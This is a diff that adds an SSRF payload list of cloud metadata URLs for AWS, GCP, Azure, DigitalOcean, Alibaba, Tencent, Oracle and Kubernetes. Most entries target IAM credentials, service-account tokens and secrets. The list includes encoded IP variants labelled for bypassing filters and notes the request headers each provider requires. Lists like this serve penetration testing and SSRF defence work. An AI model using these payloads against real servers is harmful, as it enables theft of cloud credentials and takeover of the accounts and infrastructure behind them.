@@ -1,0 +1,54 @@
+# SSRF - Cloud Metadata Endpoints
+# AWS
+http://169.254.169.254/latest/meta-data/
+http://169.254.169.254/latest/meta-data/iam/security-credentials/
+http://169.254.169.254/latest/meta-data/iam/security-credentials/ROLE_NAME
+http://169.254.169.254/latest/meta-data/public-keys/
+http://169.254.169.254/latest/meta-data/user-data/
+http://169.254.169.254/latest/dynamic/instance-identity/document
+http://169.254.169.254/latest/meta-data/identity-credentials/ec2/security-credentials/ec2-instance
+http://instance-data/latest/meta-data/
+http://instance-data/latest/meta-data/iam/security-credentials/
+
+# AWS - IP variants (for filter bypass)
+http://2852039166/latest/meta-data/
+http://0xa9fea9fe/latest/meta-data/
+
+# GCP
+http://metadata.google.internal/computeMetadata/v1/
+http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/default/token
+http://metadata.google.internal/computeMetadata/v1/instance/attributes/
+http://metadata.google.internal/computeMetadata/v1/project/attributes/
+http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/default/scopes
+http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/default/identity?audience=https://target.com
+# GCP REQUIRES header: Metadata-Flavor: Google
+
+# Azure
+http://169.254.169.254/metadata/instance?api-version=2021-02-01
+http://169.254.169.254/metadata/instance/compute?api-version=2021-02-01
+http://169.254.169.254/metadata/identity/oauth2/token?api-version=2018-02-01&resource=https://management.azure.com/
+# Azure REQUIRES header: Metadata: true
+
+# DigitalOcean
+http://169.254.169.254/metadata/v1.json
+http://169.254.169.254/metadata/v1/user-data
+http://169.254.169.254/metadata/v1/hostname
+
+# Alibaba Cloud
+http://100.100.100.200/latest/meta-data/
+http://100.100.100.200/latest/meta-data/ram/security-credentials/
+http://100.100.100.200/latest/meta-data/instance-id
+
+# Tencent Cloud
+http://metadata.tencentyun.com/latest/meta-data/
+http://metadata.tencentyun.com/latest/meta-data/cam/security-credentials/
+
+# Oracle Cloud
+http://169.254.169.254/opc/v1/instance/
+http://169.254.169.254/opc/v1/instance/metadata/
+
+# Kubernetes
+https://kubernetes.default.svc/
+https://kubernetes.default.svc/api/v1/namespaces/default/pods
+https://kubernetes.default.svc/api/v1/secrets
+/var/run/secrets/kubernetes.io/serviceaccount/token
